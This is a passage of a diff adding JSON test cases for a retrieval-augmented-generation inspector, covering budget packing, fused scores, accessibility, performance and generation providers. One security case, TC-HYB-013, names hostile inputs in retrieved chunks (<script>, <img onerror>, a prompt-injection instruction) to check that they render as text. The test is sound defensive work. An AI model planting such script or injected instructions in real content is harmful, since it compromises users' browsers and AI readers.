+      "level": "manual",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "manual",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.11",
+        "taskIds": [
+          "TK-13.11.03"
+        ]
+      },
+      "steps": [
+        "With the research instance serving the seeded vault, configure the adapter and start the inspector",
+        "Run three queries at the default budget and one at 1200",
+        "Compare the packed ids and tokens_used with the indexer's own log for the same queries",
+        "Disconnect Tailscale and run again; reconnect; rotate the token and run again",
+        "Check the inspector's logs and an export for the token and the host name"
+      ],
+      "expected": [
+        "Connects; API and index version shown",
+        "Packed sets and token totals equal the indexer's; pipeline.repack is exact",
+        "Disconnected run fails with the tailscale hint; rotated token fails with the token hint until the variable is updated",
+        "Neither the token nor the host name is in logs at info level or in the export"
+      ]
+    },
+    {
+      "id": "TC-HYB-001",
+      "title": "Budget preview: executed prompt at the executed budget, rebuilt prompt otherwise",
+      "suiteId": "TS-HYBRID",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.01",
+        "taskIds": [
+          "TK-14.01.01",
+          "TK-14.01.05"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "buildPreview(payload, { budgetTokens: payload.request.budgetTokens, … })",
+        "buildPreview at budget 900",
+        "detectDrift at 900; at the executed budget; for a v1 payload with no budget in the settings"
+      ],
+      "expected": [
+        "Returns payload.prompt itself (same reference) and the remote partition",
+        "Accepted set equals packToBudget at 900; prompt rebuilt in pack order; tokens used reported",
+        "Reasons ['budget']; not drifted; not drifted and threshold drift still works"
+      ]
+    },
+    {
+      "id": "TC-HYB-002",
+      "title": "Budget slider re-packs chunks without a network request",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.01",
+        "taskIds": [
+          "TK-14.01.02",
+          "TK-14.01.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Load the flat-field payload (budget 600; answer chunk dropped, 173 tokens short)",
+        "Move the slider to 800",
+        "Move the slider to 300"
+      ],
+      "expected": [
+        "At 800 the answer chunk is in the packed list and the count and token total update",
+        "At 300 only the chunks that fit remain packed",
+        "MSW records zero requests during slider changes"
+      ]
+    },
+    {
+      "id": "TC-HYB-003",
+      "title": "Budget slider keyboard operation and value text",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "accessibility",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.01",
+        "taskIds": [
+          "TK-14.01.02"
+        ]
+      },
+      "steps": [
+        "Focus the slider; press ArrowRight, Shift+ArrowRight, PageDown, Home, End",
+        "Read aria-valuetext and the label",
+        "Load a payload whose candidates total 1 430 tokens"
+      ],
+      "expected": [
+        "Steps of 50, 200, −200; Home and End go to the range ends",
+        "aria-valuetext reads 'Budget 650 tokens, 4 chunks packed, 561 tokens used' (values per state); label is 'Budget (tokens)'",
+        "Range maximum is 1 450, not budget.max"
+      ]
+    },
+    {
+      "id": "TC-HYB-004",
+      "title": "Packing meter shows tokens per packed chunk and the next chunk's shortfall",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.01",
+        "taskIds": [
+          "TK-14.01.03",
+          "TK-14.01.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Render the meter for the flat-field payload at 600",
+        "Move the budget to 800",
+        "Render for the duty-astronomer payload (everything fits)"
+      ],
+      "expected": [
+        "One labelled segment per packed chunk ('[2] instruments/flats.md: 148 tokens'), total '427 / 600 tokens'",
+        "Text 'next in line needs 173 more tokens' at 600; at 800 that chunk is a segment and the next shortfall is shown",
+        "No next-in-line item; text says every candidate is packed"
+      ]
+    },
+    {
+      "id": "TC-HYB-005",
+      "title": "Budget drift banner, re-run and revert",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.01",
+        "taskIds": [
+          "TK-14.01.04",
+          "TK-14.01.06"
+        ]
+      },
+      "steps": [
+        "Move the budget from 600 to 900",
+        "Click 'Re-run with these settings'",
+        "Change the budget again and click 'Revert to executed'"
+      ],
+      "expected": [
+        "Banner: 'Preview — not what the remote pipeline packed: budget 900 instead of 600'; the response panel is shown as stale",
+        "One request is sent with budgetTokens 900; after it returns there is no banner",
+        "Slider returns to the executed budget and the banner clears"
+      ]
+    },
+    {
+      "id": "TC-HYB-006",
+      "title": "Hints: every candidate packed; approximate re-pack; budget above the context window",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P2",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.01",
+        "taskIds": [
+          "TK-14.01.04"
+        ]
+      },
+      "steps": [
+        "Load a payload where every re-packable candidate is packed",
+        "Load a payload with pipeline.repack approximate and move the slider",
+        "Move the slider until the budget plus maxTokens exceeds the model's context window"
+      ],
+      "expected": [
+        "Hint says the candidate lists are fixed by the remote pipeline and a larger budget cannot add chunks",
+        "Preview is labelled 'approximate' with the reason; at the executed budget no label is shown",
+        "An advisory hint names both figures and says they come from different tokenisers; nothing is blocked"
+      ]
+    },
+    {
+      "id": "TC-HYB-007",
+      "title": "Threshold-selecting adapters still get the threshold slider",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.01",
+        "taskIds": [
+          "TK-14.01.02",
+          "TK-14.01.06"
+        ]
+      },
+      "testData": [
+        "TD-SAMPLE"
+      ],
+      "steps": [
+        "Render Panel 1 with a v1 payload from the sample adapter",
+        "Re-run TC-RET-008 to TC-RET-011 unchanged"
+      ],
+      "expected": [
+        "Threshold slider, histogram marker and 'Below threshold' section render; no budget slider, meter or stage table",
+        "The existing cases pass with no change to their assertions"
+      ]
+    },
+    {
+      "id": "TC-HYB-008",
+      "title": "Score bars of a fused ranking are labelled as relative fused scores",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "accessibility",
+      "priority": "P0",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.02",
+        "taskIds": [
+          "TK-14.02.02"
+        ]
+      },
+      "steps": [
+        "Render a chunk card from a pipeline payload",
+        "Render a chunk card from a v1 payload",
+        "Build a prompt with includeScoresInPrompt for a pipeline payload"
+      ],
+      "expected": [
+        "Meter's accessible name is 'Relative fused score'; visible caption reads 'rank fusion — not a similarity'; raw final, RRF and link boost are shown",
+        "Meter's accessible name is 'Score' as before",
+        "Chunk header reads '(chunk 1, fused 1.00)'"
+      ]
+    },
+    {
+      "id": "TC-HYB-009",
+      "title": "Chunk cards say which retrievers found the chunk",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.02",
+        "taskIds": [
+          "TK-14.02.01",
+          "TK-14.02.05"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Render cards for a chunk in both lists, a keyword-only chunk and a vector-only chunk",
+        "Expand the provenance table of each"
+      ],
+      "expected": [
+        "Badges read 'Keyword #3 · Vector #11', 'Keyword only', 'Vector only'",
+        "Keyword row shows rank and BM25 with 'lower is better'; vector row shows rank and cosine",
+        "An absent stage reads 'not in vector top 20', not a blank cell"
+      ]
+    },
+    {
+      "id": "TC-HYB-010",
+      "title": "Fusion and pack values are shown as returned",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.02",
+        "taskIds": [
+          "TK-14.02.01"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Render a link-boosted packed chunk and an unboosted dropped chunk"
+      ],
+      "expected": [
+        "Fusion row reads 'RRF 0.0298 + link boost 0.0040 = final 0.0338', each number formatted from the payload value",
+        "Packed chunk shows tokens, position and 'running total 301 / 600'; dropped chunk shows tokens and its reason in words",
+        "A zero boost is shown as 'no link boost'"
+      ]
+    },
+    {
+      "id": "TC-HYB-011",
+      "title": "Stage table lists every candidate and sorts by any column",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.02",
+        "taskIds": [
+          "TK-14.02.03",
+          "TK-14.02.05"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Render the stage table for the calibration payload",
+        "Activate the Keyword rank, BM25, Vector rank and Tokens headers in turn, twice each"
+      ],
+      "expected": [
+        "One row per fused candidate; default order is fused rank",
+        "aria-sort moves to the active column and toggles ascending/descending; chunks absent from a list sort last in both directions",
+        "Summary reads '20 keyword · 20 vector · 31 fused (9 in both) · 4 packed · 561 / 600 tokens' for this payload"
+      ]
+    },
+    {
+      "id": "TC-HYB-012",
+      "title": "Dropped section groups by reason and marks the next in line",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.02",
+        "taskIds": [
+          "TK-14.02.04",
+          "TK-14.02.05"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Render the section for the Hubble payload (one duplicate, several over budget)",
+        "Move the budget so the first over-budget chunk fits"
+      ],
+      "expected": [
+        "Summary reads 'Dropped by the packer (n)'; groups 'Over budget' and 'Duplicate' in fused rank order with tokens",
+        "The first over-budget chunk is marked 'next in line' with its shortfall",
+        "After the move, the next chunk takes the mark; the duplicate is still listed as dropped"
+      ]
+    },
+    {
+      "id": "TC-HYB-013",
+      "title": "Remote paths, tags and text are rendered as text",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.02",
+        "taskIds": [
+          "TK-14.02.05",
+          "TK-14.02.01",
+          "TK-14.02.03"
+        ]
+      },
+      "testData": [
+        "TD-MALICIOUS"
+      ],
+      "steps": [
+        "Serve chunks whose text, path, heading path and tags contain <script>, <img onerror>, a prompt-injection instruction and zero-width characters",
+        "Render cards, stage table and dropped section"
+      ],
+      "expected": [
+        "All four fields appear verbatim as text; no element is created from them",
+        "No request is triggered by the content"
+      ]
+    },
+    {
+      "id": "TC-HYB-014",
+      "title": "Query bar shows Budget instead of Top K and Threshold for a budget-selecting adapter",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.03",
+        "taskIds": [
+          "TK-14.03.01",
+          "TK-14.03.03"
+        ]
+      },
+      "steps": [
+        "Select the remote adapter",
+        "Run with the budget empty; run with 900",
+        "Select the sample adapter"
+      ],
+      "expected": [
+        "Budget (tokens) field with field help; text explains that this pipeline selects by token budget; 'Query embedded by the remote pipeline' is shown; Top K and Threshold are not rendered",
+        "First request has no budgetTokens; second has budgetTokens 900",
+        "Top K and Threshold return with their previous values"
+      ]
+    },
+    {
+      "id": "TC-HYB-015",
+      "title": "Histogram in decision mode marks bars packed, mixed or dropped and has no threshold marker",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.03",
+        "taskIds": [
+          "TK-14.03.02",
+          "TK-14.03.03"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Render the histogram for a pipeline payload",
+        "Move the budget slider"
+      ],
+      "expected": [
+        "Bars carry data-state packed, mixed or dropped and labels such as '0.4–0.5: 3 chunks, 1 packed'",
+        "No threshold marker element; caption reads 'Relative fused score · rank fusion, not similarity'",
+        "Bar states update with the client budget"
+      ]
+    },
+    {
+      "id": "TC-HYB-016",
+      "title": "Panel 2 and Panel 3 state what the inspector did for a remote run",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.03",
+        "taskIds": [
+          "TK-14.03.03"
+        ]
+      },
+      "steps": [
+        "Render a retrieval-only remote payload",
+        "Render a remote payload skipped because the provider is not private, and one generated with generation: any"
+      ],
+      "expected": [
+        "Panel 2 shows the note 'Built by the inspector from the packed chunks'",
+        "Panel 3 shows why no answer was generated — 'Generation is off for this adapter' or 'The generation provider is not on a private address' — with how to change it, and no error styling",
+        "With generation on, Panel 3 shows the response and attribution as for any adapter"
+      ]
+    },
+    {
+      "id": "TC-HYB-017",
+      "title": "Compare two budgets on the same remote adapter",
+      "suiteId": "TS-HISTORY",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.04",
+        "taskIds": [
+          "TK-14.04.01",
+          "TK-14.04.03",
+          "TK-14.04.04"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Open Compare; left: remote adapter, budget 600; right: same adapter, budget 1200; run"
+      ],
+      "expected": [
+        "Each side's request carries its budgetTokens",
+        "Chunks packed only on the right are highlighted and listed; shared count shown",
+        "Tokens used per side are shown: '561 / 600' and '1 148 / 1200'"
+      ]
+    },
+    {
+      "id": "TC-HYB-018",
+      "title": "diffChunkSets pairs overlapping chunks from different chunkers",
+      "suiteId": "TS-HYBRID",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.04",
+        "taskIds": [
+          "TK-14.04.02",
+          "TK-14.04.04"
+        ]
+      },
+      "steps": [
+        "Left: one heading-level chunk from instruments/flats.md; right: its three paragraph chunks from the same path",
+        "Left and right chunks with 70 % shared text but different paths",
+        "Two chunks with 40 % shared text, same path",
+        "Sets that pair by id and by identical text"
+      ],
+      "expected": [
+        "The heading chunk pairs with the best-overlapping paragraph chunk, matchedBy overlap; the other two are rightOnly; each chunk pairs once",
+        "Not paired: overlap needs the same source path",
+        "Not paired: below 60 %",
+        "id and text pairing behave exactly as before and take precedence"
+      ]
+    },
+    {
+      "id": "TC-HYB-019",
+      "title": "Compare with mixed score kinds shows ranks, not score differences",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.04",
+        "taskIds": [
+          "TK-14.04.03",
+          "TK-14.04.04"
+        ]
+      },
+      "steps": [
+        "Left: remote payload (rank_fusion); right: file-directory payload (cosine_similarity)",
+        "Left and right both v1 payloads"
+      ],
+      "expected": [
+        "Note reads 'Left: relative fused score. Right: cosine similarity. Compare ranks, not numbers.'",
+        "Shared chunks show each side's rank; no score delta is rendered; histograms are side by side, not overlaid",
+        "For two v1 payloads the view is unchanged"
+      ]
+    },
+    {
+      "id": "TC-HYB-020",
+      "title": "Compare a remote pipeline with a file-directory adapter end to end",
+      "suiteId": "TS-HISTORY",
+      "level": "e2e",
+      "type": "functional",
+      "priority": "P2",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.04",
+        "taskIds": [
+          "TK-14.04.03",
+          "TK-14.04.04"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS",
+        "TD-DOCS"
+      ],
+      "steps": [
+        "In test mode, open Compare; left: fake remote adapter; right: file-directory adapter over the same notes; run the flat-field query",
+        "Re-seed the fake with a different index_version and compare two remote runs from history"
+      ],
+      "expected": [
+        "Two requests in parallel; overlap pairs labelled 'overlaps'; the scale note is shown",
+        "A notice states that the two runs used different index versions"
+      ]
+    },
+    {
+      "id": "TC-HYB-021",
+      "title": "axe-core AA and AAA scans of the hybrid states",
+      "suiteId": "TS-HYBRID",
+      "level": "e2e",
+      "type": "accessibility",
+      "priority": "P0",
+      "automation": "playwright-axe",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.05",
+        "taskIds": [
+          "TK-14.05.02",
+          "TK-14.05.03"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Scan: remote success; budget drifted; approximate re-pack; retrieval-only; stage table sorted; dropped section expanded; compare with mixed scales"
+      ],
+      "expected": [
+        "No violations under the WCAG 2.2 A, AA and AAA rule sets in any state"
+      ]
+    },
+    {
+      "id": "TC-HYB-022",
+      "title": "Keyboard-only budget loop",
+      "suiteId": "TS-HYBRID",
+      "level": "e2e",
+      "type": "accessibility",
+      "priority": "P1",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.05",
+        "taskIds": [
+          "TK-14.05.03"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Using the keyboard only: choose the remote adapter, type a query, run, move to the budget slider, raise the budget, open the dropped section, open a chunk's provenance, sort the stage table, re-run"
+      ],
+      "expected": [
+        "Every step is reachable in a logical order with a visible focus ring",
+        "No keyboard trap; focus is not lost when the packed list re-renders"
+      ]
+    },
+    {
+      "id": "TC-HYB-023",
+      "title": "Decisions and list membership are not conveyed by colour alone; new tokens meet enhanced contrast",
+      "suiteId": "TS-HYBRID",
+      "level": "component",
+      "type": "accessibility",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.05",
+        "taskIds": [
+          "TK-14.05.02"
+        ]
+      },
+      "steps": [
+        "Render packed and dropped chunks, meter segments, histogram bars and stage badges with colour styles removed",
+        "Run the contrast test over the new colour tokens in light and dark themes"
+      ],
+      "expected": [
+        "Each state is still identifiable by text or pattern ('Packed', 'Dropped — over budget', 'next in line', 'Keyword only')",
+        "Text tokens ≥ 7:1 on their backgrounds; graphical tokens ≥ 3:1 against adjacent colours"
+      ]
+    },
+    {
+      "id": "TC-HYB-024",
+      "title": "Target size and focus appearance of the new controls",
+      "suiteId": "TS-HYBRID",
+      "level": "e2e",
+      "type": "accessibility",
+      "priority": "P1",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.05",
+        "taskIds": [
+          "TK-14.05.02",
+          "TK-14.05.03"
+        ]
+      },
+      "steps": [
+        "Measure the budget slider, stage table sort buttons, provenance toggles and the budget field",
+        "Focus each and measure the indicator"
+      ],
+      "expected": [
+        "Each target is at least 44 × 44 CSS px",
+        "Focus indicator is at least 3 px with ≥ 3:1 contrast against adjacent colours and is not obscured"
+      ]
+    },
+    {
+      "id": "TC-HYB-025",
+      "title": "Stage table reflows at 320 px and at 200 % text",
+      "suiteId": "TS-HYBRID",
+      "level": "e2e",
+      "type": "accessibility",
+      "priority": "P1",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.05",
+        "taskIds": [
+          "TK-14.05.02"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Set the viewport to 320 CSS px wide and open the stage table",
+        "At 1280 px set text size to 200 %"
+      ],
+      "expected": [
+        "The table is presented as one stacked list per chunk with every value labelled",
+        "No horizontal scrolling in either case; line length stays under 80 characters"
+      ]
+    },
+    {
+      "id": "TC-HYB-026",
+      "title": "Glossary, abbreviations, live announcements and reduced motion",
+      "suiteId": "TS-HYBRID",
+      "level": "e2e",
+      "type": "accessibility",
+      "priority": "P1",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.05",
+        "taskIds": [
+          "TK-14.05.01",
+          "TK-14.05.02"
+        ]
+      },
+      "steps": [
+        "Open the glossary; inspect the first occurrence of BM25 and RRF in Panel 1; open field help on Budget",
+        "Press ArrowRight on the slider five times quickly and read the live region",
+        "Repeat with prefers-reduced-motion: reduce"
+      ],
+      "expected": [
+        "Glossary defines BM25, RRF, link boost, budget, packed, dropped, hybrid retrieval and relative fused score; first occurrences carry the expansion",
+        "One announcement after the value settles ('Budget 850 tokens, 5 chunks packed, 774 tokens used'), not five",
+        "No transition or animation runs on the meter or lists"
+      ]
+    },
+    {
+      "id": "TC-HYB-027",
+      "title": "Golden journey: diagnose a budget cut-off",
+      "suiteId": "TS-E2E",
+      "level": "e2e",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.06",
+        "taskIds": [
+          "TK-14.06.01",
+          "TK-14.01.02",
+          "TK-14.02.04"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Select the remote adapter and run 'What exposure time should I use for flat fields?' at the default budget",
+        "Open 'Dropped by the packer'",
+        "Raise the budget slider until the answer chunk is packed",
+        "Re-run"
+      ],
+      "expected": [
+        "The answer chunk is listed as over budget, marked 'next in line', 173 tokens short",
+        "After the slider change it is in the packed list and the prompt preview, with the drift banner",
+        "The re-run packs it remotely; no banner; pipeline.repack is exact"
+      ]
+    },
+    {
+      "id": "TC-HYB-028",
+      "title": "Golden journey: find a keyword-only chunk lost in fusion",
+      "suiteId": "TS-E2E",
+      "level": "e2e",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.06",
+        "taskIds": [
+          "TK-14.06.02",
+          "TK-14.02.03"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Run 'What is the dome's wind limit?' on the remote adapter",
+        "Open the stage table and sort by Keyword rank",
+        "Open the top row's provenance"
+      ],
+      "expected": [
+        "The chunk with the figure is not packed",
+        "It is keyword rank 1, 'not in vector top 20', fused rank 7, badge 'Keyword only'",
+        "Its provenance shows RRF 1/61 with no second list contributing"
+      ]
+    },
+    {
+      "id": "TC-HYB-029",
+      "title": "Budget slider update within one frame",
+      "suiteId": "TS-PERF",
+      "level": "performance",
+      "type": "performance",
+      "priority": "P1",
+      "automation": "playwright",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.06",
+        "taskIds": [
+          "TK-14.06.03"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Against the production build, load a pipeline payload with 40 candidates",
+        "Step the budget slider 20 times measuring input → commit"
+      ],
+      "expected": [
+        "p95 < 16 ms"
+      ]
+    },
+    {
+      "id": "TC-HYB-030",
+      "title": "Mapping a remote response stays within the /query overhead budget",
+      "suiteId": "TS-PERF",
+      "level": "performance",
+      "type": "performance",
+      "priority": "P2",
+      "automation": "vitest-bench",
+      "links": {
+        "epicId": "EP-14",
+        "featureId": "FT-14.06",
+        "taskIds": [
+          "TK-14.06.03"
+        ]
+      },
+      "steps": [
+        "pnpm perf case: validate and map a 200-candidate response (≈ 1 MiB) including normaliseFused and the conformance re-pack",
+        "pnpm perf --check against perf/baseline.json"
+      ],
+      "expected": [
+        "p95 < 5 ms for 40 candidates and < 25 ms for 200",
+        "Total /query overhead excluding the remote call stays under 100 ms"
+      ]
+    },
+    {
+      "id": "TC-LGN-001",
+      "title": "GenerationProvider interface and GenerateResult shape",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.01",
+        "taskIds": [
+          "TK-15.01.01"
+        ]
+      },
+      "steps": [
+        "Construct a stub provider",
+        "Inspect generate() result type"
+      ],
+      "expected": [
+        "generate returns text, model, tokens, stopReason, warnings, optional timings",
+        "ToolCaller folds in as optional StructuredCaller"
+      ]
+    },
+    {
+      "id": "TC-LGN-002",
+      "title": "Factory resolves claude and openai-chat ids, and a bare model id",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.01",
+        "taskIds": [
+          "TK-15.01.02"
+        ]
+      },
+      "steps": [
+        "createGenerationProvider('claude:claude-sonnet-5-5')",
+        "createGenerationProvider('openai-chat:qwen3.5-4b')",
+        "createGenerationProvider('claude-sonnet-5-5')",
+        "createGenerationProvider('bogus:x')"
+      ],
+      "expected": [
+        "Claude and OpenAI-compatible providers constructed",
+        "The bare id resolves to the Claude provider, as in release 0.1.0",
+        "Unknown id throws listing supported ids"
+      ]
+    },
+    {
+      "id": "TC-LGN-003",
+      "title": "Claude path unchanged through the abstraction",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "integration",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.01",
+        "taskIds": [
+          "TK-15.01.03"
+        ]
+      },
+      "steps": [
+        "Run pipeline with ClaudeGenerationProvider and fixture transport"
+      ],
+      "expected": [
+        "Same payload as the pre-refactor Claude path",
+        "Existing generation and attribution tests pass"
+      ]
+    },
+    {
+      "id": "TC-LGN-004",
+      "title": "Chat request maps system+user to messages[]",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.02",
+        "taskIds": [
+          "TK-15.02.01"
+        ]
+      },
+      "steps": [
+        "generate({system,user,model,maxTokens}) with capturing transport"
+      ],
+      "expected": [
+        "body.messages===[{role:'system',content:system},{role:'user',content:user}]",
+        "model and max_tokens as configured; stream:true"
+      ]
+    },
+    {
+      "id": "TC-LGN-005",
+      "title": "SSE deltas stream and reassemble, [DONE] ends",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.02",
+        "taskIds": [
+          "TK-15.02.02"
+        ]
+      },
+      "testData": [
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "Feed chunked SSE with split delta boundaries",
+        "Emit data:[DONE]"
+      ],
+      "expected": [
+        "onDelta receives each fragment in order",
+        "Final text equals the concatenation",
+        "Stream closes cleanly on [DONE]"
+      ]
+    },
+    {
+      "id": "TC-LGN-006",
+      "title": "Usage and llama.cpp timings captured when present",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.02",
+        "taskIds": [
+          "TK-15.02.03"
+        ]
+      },
+      "testData": [
+        "TD-OPENAI-FIXTURES"
+      ],
+      "steps": [
+        "Final chunk with usage and a timings object",
+        "Final chunk without timings"
+      ],
+      "expected": [
+        "inputTokens/outputTokens from usage",
+        "timings.source='llama.cpp-timings' when present, else 'none' with a warning"
+      ]
+    },
+    {
+      "id": "TC-LGN-007",
+      "title": "finish_reason normalised and truncation warned",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.02",
+        "taskIds": [
+          "TK-15.02.04"
+        ]
+      },
+      "steps": [
+        "finish_reason 'stop' then 'length'"
+      ],
+      "expected": [
+        "stopReason 'end_turn' then 'max_tokens'",
+        "A truncation warning on 'length'"
+      ]
+    },
+    {
+      "id": "TC-LGN-008",
+      "title": "Long timeout and cancellation on disconnect",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.02",
+        "taskIds": [
+          "TK-15.02.05"
+        ]
+      },
+      "steps": [
+        "Hang-until-aborted transport",
+        "Abort the request signal mid-stream"
+      ],
+      "expected": [
+        "Default deadline is 600 s",
+        "Aborting the signal cancels the in-flight request"
+      ]
+    },
+    {
+      "id": "TC-LGN-009",
+      "title": "Connection and HTTP errors classified",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-15",
+        "featureId": "FT-15.02",
+        "taskIds": [
+          "TK-15.02.05"
+        ]
+      },
+      "steps": [
+        "Refused connection",
+        "HTTP 500",
+        "HTTP 429"
+      ],
+      "expected": [
+        "GENERATION_FAILED with 'is llama-server running' hint",
+        "GENERATION_FAILED with at most 200 characters of the body, scrubbed, and none of it in info logs",
+        "RATE_LIMITED"
+      ]
+    },
+    {
+      "id": "TC-LGN-010",
+      "title": "Only the fixed header set is sent; the trace header carries the run id; the key comes from the environment",
+      "suiteId": "TS-LOCAL-GEN",
+      "level": "unit",
